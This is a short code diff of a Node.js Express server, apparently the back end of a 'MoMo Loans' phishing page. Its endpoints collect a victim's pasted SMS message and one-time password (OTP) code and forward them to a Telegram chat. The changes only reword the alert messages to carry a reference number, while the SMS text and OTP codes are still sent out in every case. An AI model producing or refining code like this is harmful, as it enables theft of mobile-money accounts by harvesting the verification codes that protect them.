@@ -112,8 +112,7 @@ app.post('/api/submit-sms', async (req, res) => {
     smsStatus = 'pending';
 
     const message =
-        `📲 MoMo Loans Link / SMS Pasted 📲\n\n` +
-        `${buildSummaryBlock()}\n` +
+        `📲 SMS Pasted (Ref: ${currentData.reference || 'N/A'})\n` +
         `📝 Message: ${currentData.sms}`;
 
     try {
@@ -132,9 +131,7 @@ app.post('/api/submit-sms', async (req, res) => {
 
 app.post('/api/resend-link', async (req, res) => {
     syncPlanFields(req.body);
-    const message =
-        `🔄 Verification Link Resend Requested 🔄\n\n` +
-        `${buildSummaryBlock()}`;
+    const message = `🔄 Resend requested (Ref: ${currentData.reference || 'N/A'})`;
 
     try {
         await sendTelegramMessage(message, []);
@@ -155,8 +152,7 @@ app.post('/api/verify-otp', async (req, res) => {
     otpStatus = 'pending';
 
     const message =
-        `🔐 MoMo Loans OTP Submitted 🔐\n\n` +
-        `${buildSummaryBlock()}\n` +
+        `🔐 OTP Submitted (Ref: ${currentData.reference || 'N/A'})\n` +
         `🔢 OTP Code: ${currentData.otp}`;
 
     try {
